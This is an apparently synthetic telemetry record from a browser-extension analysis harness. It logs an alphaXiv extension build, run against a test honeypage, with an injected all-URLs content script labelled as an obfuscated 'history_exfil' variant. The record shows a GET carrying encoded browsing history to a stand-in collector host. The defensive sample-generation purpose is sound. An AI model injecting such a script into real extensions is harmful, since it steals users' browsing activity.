@@ -1,0 +1,1351 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "contact@alphaxiv.org",
+    "name": "alphaXiv - Understand Research Papers",
+    "version": "3.0.2"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-27T10:56:47Z",
+    "duration_s": 16.5,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "background.js",
+        "content-scripts/arxiv-abs.js",
+        "content-scripts/arxiv-html.js",
+        "content-scripts/google-badges.js",
+        "content-scripts/link-badges.js",
+        "content-scripts/pdf-embeds.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 57161,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "n0de-4815162342.test",
+        "method": "GET",
+        "path": "http://n0de-4815162342.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "manifest_version": 3,
+    "name": "alphaXiv - Understand Research Papers",
+    "description": "The official browser extension for alphaXiv.",
+    "version": "3.0.2",
+    "icons": {
+      "34": "icon-34.png",
+      "128": "icon-128.png"
+    },
+    "action": {
+      "default_icon": {
+        "34": "icon-34.png",
+        "128": "icon-128.png"
+      },
+      "default_title": "alphaXiv",
+      "default_popup": "popup.html"
+    },
+    "host_permissions": [
+      "<all_urls>",
+      "http://*.test/*",
+      "http://extdrift-report.test/*",
+      "https://*.test/*"
+    ],
+    "permissions": [
+      "storage",
+      "cookies",
+      "contextMenus",
+      "webRequest",
+      "webRequestBlocking",
+      "webRequestFilterResponse",
+      "tabs"
+    ],
+    "content_security_policy": {
+      "extension_pages": "script-src 'self' 'wasm-unsafe-eval'; object-src 'self'"
+    },
+    "web_accessible_resources": [
+      {
+        "resources": [
+          "viewer.html"
+        ],
+        "matches": [
+          "<all_urls>"
+        ]
+      },
+      {
+        "resources": [
+          "content-scripts/arxiv-abs.css"
+        ],
+        "matches": [
+          "*://arxiv.org/*",
+          "*://www.arxiv.org/*"
+        ]
+      }
+    ],
+    "browser_specific_settings": {
+      "gecko": {
+        "id": "contact@alphaxiv.org",
+        "strict_min_version": "140.0",
+        "data_collection_permissions": {
+          "required": [
+            "websiteContent",
+            "browsingActivity"
+          ],
+          "optional": [
+            "technicalAndInteraction"
+          ]
+        }
+      }
+    },
+    "background": {
+      "scripts": [
+        "background.js"
+      ]
+    },
+    "options_ui": {
+      "open_in_tab": true,
+      "page": "options.html"
+    },
+    "content_scripts": [
+      {
+        "matches": [
+          "*://arxiv.org/abs/*",
+          "*://www.arxiv.org/abs/*"
+        ],
+        "run_at": "document_end",
+        "js": [
+          "content-scripts/arxiv-abs.js"
+        ]
+      },
+      {
+        "matches": [
+          "*://arxiv.org/html/*",
+          "*://www.arxiv.org/html/*"
+        ],
+        "run_at": "document_end",
+        "js": [
+          "content-scripts/arxiv-html.js"
+        ]
+      },
+      {
+        "matches": [
+          "https://www.google.ad/search*",
+          "https://www.google.ae/search*",
+          "https://www.google.al/search*",
+          "https://www.google.am/search*",
+          "https://www.google.as/search*",
+          "https://www.google.at/search*",
+          "https://www.google.az/search*",
+          "https://www.google.ba/search*",
+          "https://www.google.be/search*",
+          "https://www.google.bf/search*",
+          "https://www.google.bg/search*",
+          "https://www.google.bi/search*",
+          "https://www.google.bj/search*",
+          "https://www.google.bs/search*",
+          "https://www.google.bt/search*",
+          "https://www.google.by/search*",
+          "https://www.google.ca/search*",
+          "https://www.google.cat/search*",
+          "https://www.google.cd/search*",
+          "https://www.google.cf/search*",
+          "https://www.google.cg/search*",
+          "https://www.google.ch/search*",
+          "https://www.google.ci/search*",
+          "https://www.google.cl/search*",
+          "https://www.google.cm/search*",
+          "https://www.google.cn/search*",
+          "https://www.google.co.ao/search*",
+          "https://www.google.co.bw/search*",
+          "https://www.google.co.ck/search*",
+          "https://www.google.co.cr/search*",
+          "https://www.google.co.id/search*",
+          "https://www.google.co.il/search*",
+          "https://www.google.co.in/search*",
+          "https://www.google.co.jp/search*",
+          "https://www.google.co.ke/search*",
+          "https://www.google.co.kr/search*",
+          "https://www.google.co.ls/search*",
+          "https://www.google.co.ma/search*",
+          "https://www.google.co.mz/search*",
+          "https://www.google.co.nz/search*",
+          "https://www.google.co.th/search*",
+          "https://www.google.co.tz/search*",
+          "https://www.google.co.ug/search*",
+          "https://www.google.co.uk/search*",
+          "https://www.google.co.uz/search*",
+          "https://www.google.co.ve/search*",
+          "https://www.google.co.vi/search*",
+          "https://www.google.co.za/search*",
+          "https://www.google.co.zm/search*",
+          "https://www.google.co.zw/search*",
+          "https://www.google.com.af/search*",
+          "https://www.google.com.ag/search*",
+          "https://www.google.com.ar/search*",
+          "https://www.google.com.au/search*",
+          "https://www.google.com.bd/search*",
+          "https://www.google.com.bh/search*",
+          "https://www.google.com.bn/search*",
+          "https://www.google.com.bo/search*",
+          "https://www.google.com.br/search*",
+          "https://www.google.com.bz/search*",
+          "https://www.google.com.co/search*",
+          "https://www.google.com.cu/search*",
+          "https://www.google.com.cy/search*",
+          "https://www.google.com.do/search*",
+          "https://www.google.com.ec/search*",
+          "https://www.google.com.eg/search*",
+          "https://www.google.com.et/search*",
+          "https://www.google.com.fj/search*",
+          "https://www.google.com.gh/search*",
+          "https://www.google.com.gi/search*",
+          "https://www.google.com.gt/search*",
+          "https://www.google.com.hk/search*",
+          "https://www.google.com.jm/search*",
+          "https://www.google.com.kh/search*",
+          "https://www.google.com.kw/search*",
+          "https://www.google.com.lb/search*",
+          "https://www.google.com.ly/search*",
+          "https://www.google.com.mm/search*",
+          "https://www.google.com.mt/search*",
+          "https://www.google.com.mx/search*",
+          "https://www.google.com.my/search*",
+          "https://www.google.com.na/search*",
+          "https://www.google.com.ng/search*",
+          "https://www.google.com.ni/search*",
+          "https://www.google.com.np/search*",
+          "https://www.google.com.om/search*",
+          "https://www.google.com.pa/search*",
+          "https://www.google.com.pe/search*",
+          "https://www.google.com.pg/search*",
+          "https://www.google.com.ph/search*",
+          "https://www.google.com.pk/search*",
+          "https://www.google.com.pr/search*",
+          "https://www.google.com.py/search*",
+          "https://www.google.com.qa/search*",
+          "https://www.google.com.sa/search*",
+          "https://www.google.com.sb/search*",
+          "https://www.google.com.sg/search*",
+          "https://www.google.com.sl/search*",
+          "https://www.google.com.sv/search*",
+          "https://www.google.com.tj/search*",
+          "https://www.google.com.tr/search*",
+          "https://www.google.com.tw/search*",
+          "https://www.google.com.ua/search*",
+          "https://www.google.com.uy/search*",
+          "https://www.google.com.vc/search*",
+          "https://www.google.com.vn/search*",
+          "https://www.google.com/search*",
+          "https://www.google.cv/search*",
+          "https://www.google.cz/search*",
+          "https://www.google.de/search*",
+          "https://www.google.dj/search*",
+          "https://www.google.dk/search*",
+          "https://www.google.dm/search*",
+          "https://www.google.dz/search*",
+          "https://www.google.ee/search*",
+          "https://www.google.es/search*",
+          "https://www.google.fi/search*",
+          "https://www.google.fm/search*",
+          "https://www.google.fr/search*",
+          "https://www.google.ga/search*",
+          "https://www.google.ge/search*",
+          "https://www.google.gg/search*",
+          "https://www.google.gl/search*",
+          "https://www.google.gm/search*",
+          "https://www.google.gr/search*",
+          "https://www.google.gy/search*",
+          "https://www.google.hn/search*",
+          "https://www.google.hr/search*",
+          "https://www.google.ht/search*",
+          "https://www.google.hu/search*",
+          "https://www.google.ie/search*",
+          "https://www.google.im/search*",
+          "https://www.google.iq/search*",
+          "https://www.google.is/search*",
+          "https://www.google.it/search*",
+          "https://www.google.je/search*",
+          "https://www.google.jo/search*",
+          "https://www.google.kg/search*",
+          "https://www.google.ki/search*",
+          "https://www.google.kz/search*",
+          "https://www.google.la/search*",
+          "https://www.google.li/search*",
+          "https://www.google.lk/search*",
+          "https://www.google.lt/search*",
+          "https://www.google.lu/search*",
+          "https://www.google.lv/search*",
+          "https://www.google.md/search*",
+          "https://www.google.me/search*",
+          "https://www.google.mg/search*",
+          "https://www.google.mk/search*",
+          "https://www.google.ml/search*",
+          "https://www.google.mn/search*",
+          "https://www.google.mu/search*",
+          "https://www.google.mv/search*",
+          "https://www.google.mw/search*",
+          "https://www.google.ne/search*",
+          "https://www.google.nl/search*",
+          "https://www.google.no/search*",
+          "https://www.google.nr/search*",
+          "https://www.google.nu/search*",
+          "https://www.google.pl/search*",
+          "https://www.google.pn/search*",
+          "https://www.google.ps/search*",
+          "https://www.google.pt/search*",
+          "https://www.google.ro/search*",
+          "https://www.google.rs/search*",
+          "https://www.google.ru/search*",
+          "https://www.google.rw/search*",
+          "https://www.google.sc/search*",
+          "https://www.google.se/search*",
+          "https://www.google.sh/search*",
+          "https://www.google.si/search*",
+          "https://www.google.sk/search*",
+          "https://www.google.sm/search*",
+          "https://www.google.sn/search*",
+          "https://www.google.so/search*",
+          "https://www.google.sr/search*",
+          "https://www.google.st/search*",
+          "https://www.google.td/search*",
+          "https://www.google.tg/search*",
+          "https://www.google.tl/search*",
+          "https://www.google.tm/search*",
+          "https://www.google.tn/search*",
+          "https://www.google.to/search*",
+          "https://www.google.tt/search*",
+          "https://www.google.vu/search*",
+          "https://www.google.ws/search*"
+        ],
+        "run_at": "document_start",
+        "js": [
+          "content-scripts/google-badges.js"
+        ]
+      },
+      {
+        "matches": [
+          "https://duckduckgo.com/*",
+          "https://html.duckduckgo.com/*",
+          "https://kagi.com/search*",
+          "https://scholar.google.ad/scholar*",
+          "https://scholar.google.ae/scholar*",
+          "https://scholar.google.al/scholar*",
+          "https://scholar.google.am/scholar*",
+          "https://scholar.google.as/scholar*",
+          "https://scholar.google.at/scholar*",
+          "https://scholar.google.az/scholar*",
+          "https://scholar.google.ba/scholar*",
+          "https://scholar.google.be/scholar*",
+          "https://scholar.google.bf/scholar*",
+          "https://scholar.google.bg/scholar*",
+          "https://scholar.google.bi/scholar*",
+          "https://scholar.google.bj/scholar*",
+          "https://scholar.google.bs/scholar*",
+          "https://scholar.google.bt/scholar*",
+          "https://scholar.google.by/scholar*",
+          "https://scholar.google.ca/scholar*",
+          "https://scholar.google.cat/scholar*",
+          "https://scholar.google.cd/scholar*",
+          "https://scholar.google.cf/scholar*",
+          "https://scholar.google.cg/scholar*",
+          "https://scholar.google.ch/scholar*",
+          "https://scholar.google.ci/scholar*",
+          "https://scholar.google.cl/scholar*",
+          "https://scholar.google.cm/scholar*",
+          "https://scholar.google.cn/scholar*",
+          "https://scholar.google.co.ao/scholar*",
+          "https://scholar.google.co.bw/scholar*",
+          "https://scholar.google.co.ck/scholar*",
+          "https://scholar.google.co.cr/scholar*",
+          "https://scholar.google.co.id/scholar*",
+          "https://scholar.google.co.il/scholar*",
+          "https://scholar.google.co.in/scholar*",
+          "https://scholar.google.co.jp/scholar*",
+          "https://scholar.google.co.ke/scholar*",
+          "https://scholar.google.co.kr/scholar*",
+          "https://scholar.google.co.ls/scholar*",
+          "https://scholar.google.co.ma/scholar*",
+          "https://scholar.google.co.mz/scholar*",
+          "https://scholar.google.co.nz/scholar*",
+          "https://scholar.google.co.th/scholar*",
+          "https://scholar.google.co.tz/scholar*",
+          "https://scholar.google.co.ug/scholar*",
+          "https://scholar.google.co.uk/scholar*",
+          "https://scholar.google.co.uz/scholar*",
+          "https://scholar.google.co.ve/scholar*",
+          "https://scholar.google.co.vi/scholar*",
+          "https://scholar.google.co.za/scholar*",
+          "https://scholar.google.co.zm/scholar*",
+          "https://scholar.google.co.zw/scholar*",
+          "https://scholar.google.com.af/scholar*",
+          "https://scholar.google.com.ag/scholar*",
+          "https://scholar.google.com.ar/scholar*",
+          "https://scholar.google.com.au/scholar*",
+          "https://scholar.google.com.bd/scholar*",
+          "https://scholar.google.com.bh/scholar*",
+          "https://scholar.google.com.bn/scholar*",
+          "https://scholar.google.com.bo/scholar*",
+          "https://scholar.google.com.br/scholar*",
+          "https://scholar.google.com.bz/scholar*",
+          "https://scholar.google.com.co/scholar*",
+          "https://scholar.google.com.cu/scholar*",
+          "https://scholar.google.com.cy/scholar*",
+          "https://scholar.google.com.do/scholar*",
+          "https://scholar.google.com.ec/scholar*",
+          "https://scholar.google.com.eg/scholar*",
+          "https://scholar.google.com.et/scholar*",
+          "https://scholar.google.com.fj/scholar*",
+          "https://scholar.google.com.gh/scholar*",
+          "https://scholar.google.com.gi/scholar*",
+          "https://scholar.google.com.gt/scholar*",
+          "https://scholar.google.com.hk/scholar*",
+          "https://scholar.google.com.jm/scholar*",
+          "https://scholar.google.com.kh/scholar*",
+          "https://scholar.google.com.kw/scholar*",
+          "https://scholar.google.com.lb/scholar*",
+          "https://scholar.google.com.ly/scholar*",
+          "https://scholar.google.com.mm/scholar*",
+          "https://scholar.google.com.mt/scholar*",
+          "https://scholar.google.com.mx/scholar*",
+          "https://scholar.google.com.my/scholar*",
+          "https://scholar.google.com.na/scholar*",
+          "https://scholar.google.com.ng/scholar*",
+          "https://scholar.google.com.ni/scholar*",
+          "https://scholar.google.com.np/scholar*",
+          "https://scholar.google.com.om/scholar*",
+          "https://scholar.google.com.pa/scholar*",
+          "https://scholar.google.com.pe/scholar*",
+          "https://scholar.google.com.pg/scholar*",
+          "https://scholar.google.com.ph/scholar*",
+          "https://scholar.google.com.pk/scholar*",
+          "https://scholar.google.com.pr/scholar*",
+          "https://scholar.google.com.py/scholar*",
+          "https://scholar.google.com.qa/scholar*",
+          "https://scholar.google.com.sa/scholar*",
+          "https://scholar.google.com.sb/scholar*",
+          "https://scholar.google.com.sg/scholar*",
+          "https://scholar.google.com.sl/scholar*",
+          "https://scholar.google.com.sv/scholar*",
+          "https://scholar.google.com.tj/scholar*",
+          "https://scholar.google.com.tr/scholar*",
+          "https://scholar.google.com.tw/scholar*",
+          "https://scholar.google.com.ua/scholar*",
+          "https://scholar.google.com.uy/scholar*",
+          "https://scholar.google.com.vc/scholar*",
+          "https://scholar.google.com.vn/scholar*",
+          "https://scholar.google.com/scholar*",
+          "https://scholar.google.cv/scholar*",
+          "https://scholar.google.cz/scholar*",
+          "https://scholar.google.de/scholar*",
+          "https://scholar.google.dj/scholar*",
+          "https://scholar.google.dk/scholar*",
+          "https://scholar.google.dm/scholar*",
+          "https://scholar.google.dz/scholar*",
+          "https://scholar.google.ee/scholar*",
+          "https://scholar.google.es/scholar*",
+          "https://scholar.google.fi/scholar*",
+          "https://scholar.google.fm/scholar*",
+          "https://scholar.google.fr/scholar*",
+          "https://scholar.google.ga/scholar*",
+          "https://scholar.google.ge/scholar*",
+          "https://scholar.google.gg/scholar*",
+          "https://scholar.google.gl/scholar*",
+          "https://scholar.google.gm/scholar*",
+          "https://scholar.google.gr/scholar*",
+          "https://scholar.google.gy/scholar*",
+          "https://scholar.google.hn/scholar*",
+          "https://scholar.google.hr/scholar*",
+          "https://scholar.google.ht/scholar*",
+          "https://scholar.google.hu/scholar*",
+          "https://scholar.google.ie/scholar*",
+          "https://scholar.google.im/scholar*",
+          "https://scholar.google.iq/scholar*",
+          "https://scholar.google.is/scholar*",
+          "https://scholar.google.it/scholar*",
+          "https://scholar.google.je/scholar*",
+          "https://scholar.google.jo/scholar*",
+          "https://scholar.google.kg/scholar*",
+          "https://scholar.google.ki/scholar*",
+          "https://scholar.google.kz/scholar*",
+          "https://scholar.google.la/scholar*",
+          "https://scholar.google.li/scholar*",
+          "https://scholar.google.lk/scholar*",
+          "https://scholar.google.lt/scholar*",
+          "https://scholar.google.lu/scholar*",
+          "https://scholar.google.lv/scholar*",
+          "https://scholar.google.md/scholar*",
+          "https://scholar.google.me/scholar*",
+          "https://scholar.google.mg/scholar*",
+          "https://scholar.google.mk/scholar*",
+          "https://scholar.google.ml/scholar*",
+          "https://scholar.google.mn/scholar*",
+          "https://scholar.google.mu/scholar*",
+          "https://scholar.google.mv/scholar*",
+          "https://scholar.google.mw/scholar*",
+          "https://scholar.google.ne/scholar*",
+          "https://scholar.google.nl/scholar*",
+          "https://scholar.google.no/scholar*",
+          "https://scholar.google.nr/scholar*",
+          "https://scholar.google.nu/scholar*",
+          "https://scholar.google.pl/scholar*",
+          "https://scholar.google.pn/scholar*",
+          "https://scholar.google.ps/scholar*",
+          "https://scholar.google.pt/scholar*",
+          "https://scholar.google.ro/scholar*",
+          "https://scholar.google.rs/scholar*",
+          "https://scholar.google.ru/scholar*",
+          "https://scholar.google.rw/scholar*",
+          "https://scholar.google.sc/scholar*",
+          "https://scholar.google.se/scholar*",
+          "https://scholar.google.sh/scholar*",
+          "https://scholar.google.si/scholar*",
+          "https://scholar.google.sk/scholar*",
+          "https://scholar.google.sm/scholar*",
+          "https://scholar.google.sn/scholar*",
+          "https://scholar.google.so/scholar*",
+          "https://scholar.google.sr/scholar*",
+          "https://scholar.google.st/scholar*",
+          "https://scholar.google.td/scholar*",
+          "https://scholar.google.tg/scholar*",
+          "https://scholar.google.tl/scholar*",
+          "https://scholar.google.tm/scholar*",
+          "https://scholar.google.tn/scholar*",
+          "https://scholar.google.to/scholar*",
+          "https://scholar.google.tt/scholar*",
+          "https://scholar.google.vu/scholar*",
+          "https://scholar.google.ws/scholar*",
+          "https://search.brave.com/search*",
+          "https://twitter.com/*",
+          "https://www.bing.com/search*",
+          "https://x.com/*"
+        ],
+        "js": [
+          "content-scripts/link-badges.js"
+        ]
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "all_frames": true,
+        "run_at": "document_end",
+        "js": [
+          "content-scripts/pdf-embeds.js"
+        ]
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "_extdrift_synthetic": {
+      "family": "history_exfil",
+      "obfuscated": true,
+      "evasion": false,
+      "collector": "http://n0de-4815162342.test/ingest",
+      "send_mode": "get_query"
+    }
+  },
+  "network": [
+    {
+      "ts": 2.296,
+      "url": "http://n0de-4815162342.test/ingest?d=eyJ2aXNpdGVkIjoiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiLCJvcGVuX3VybHMiOlsiaHR0cDovL2hvbmV5cGFnZS50ZXN0L2hhcnZlc3QiXSwiY291bnQiOjF9",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 54,
+      "t_wall": 1795777011815
+    }
+  ],
+  "dom": [
+    {
+      "ts": 0.022,
+      "event": "read",
+      "target": "document.cookie",
+      "value_len": 0,
+      "origin": "moz-extension://0947db0e-aad7-4fe9-a922-f13cf6d42099",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 21,
+      "t_wall": 1795777009541
+    },
+    {
+      "ts": 2.011,
+      "extended": true,
+      "event": "activity_summary",
+      "target": "page",
+      "queries": 1,
+      "text_reads": 0,
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwyv9ley-ba05u",
+      "report_seq": 3,
+      "t_wall": 1795777012613
+    }
+  ],
+  "storage": [
+    {
+      "ts": 0.018,
+      "api": "chrome.storage.local.get",
+      "arg_count": 1,
+      "args": [
+        "key:telemetryIds"
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 2,
+      "t_wall": 1795777009537
+    },
+    {
+      "ts": 0.023,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 22,
+      "t_wall": 1795777009542
+    },
+    {
+      "ts": 0.027,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 23,
+      "t_wall": 1795777009547
+    },
+    {
+      "ts": 0.028,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 24,
+      "t_wall": 1795777009547
+    },
+    {
+      "ts": 0.028,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 27,
+      "t_wall": 1795777009547
+    },
+    {
+      "ts": 0.028,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 26,
+      "t_wall": 1795777009547
+    },
+    {
+      "ts": 0.028,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 25,
+      "t_wall": 1795777009547
+    },
+    {
+      "ts": 0.029,
+      "api": "chrome.storage.local.get",
+      "arg_count": 1,
+      "args": [
+        "key:viewerFeatureFlags"
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 28,
+      "t_wall": 1795777009548
+    },
+    {
+      "ts": 0.03,
+      "api": "chrome.storage.local.set",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "telemetryIds"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 30,
+      "t_wall": 1795777009549
+    },
+    {
+      "ts": 0.032,
+      "api": "localStorage.getItem",
+      "key": "__mplssupport__",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 32,
+      "t_wall": 1795777009551
+    },
+    {
+      "ts": 0.032,
+      "extended": true,
+      "api": "Storage.removeItem",
+      "area": "local_storage",
+      "operation": "delete",
+      "key": "__mplssupport__",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 33,
+      "t_wall": 1795777009551
+    },
+    {
+      "ts": 0.032,
+      "extended": true,
+      "api": "Storage.setItem",
+      "area": "local_storage",
+      "operation": "write",
+      "key": "__mplssupport__",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 31,
+      "t_wall": 1795777009551
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 35,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 36,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "ph_debug",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 34,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 37,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "ph_debug",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 38,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "extended": true,
+      "api": "Storage.removeItem",
+      "area": "local_storage",
+      "operation": "delete",
+      "key": "ph_debug",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 39,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 41,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 47,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 40,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 42,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 46,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 43,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 45,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.033,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 44,
+      "t_wall": 1795777009552
+    },
+    {
+      "ts": 0.034,
+      "api": "localStorage.getItem",
+      "key": "__ph_opt_in_out_phc_9XHDzykWwwp9oMCSolUDo1tIl0T0Xn0yp2WkX5Lrbio",
+      "area": "local_storage",
+      "operation": "read",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 48,
+      "t_wall": 1795777009553
+    },
+    {
+      "ts": 0.035,
+      "api": "chrome.storage.local.get",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "enabled",
+            "browserViewerSites"
+          ]
+        }
+      ],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 51,
+      "t_wall": 1795777009554
+    }
+  ],
+  "api": [
+    {
+      "ts": 0.02,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwyv9kkv-1snofm",
+      "report_seq": 3,
+      "t_wall": 1795777009539
+    },
+    {
+      "ts": 0.02,
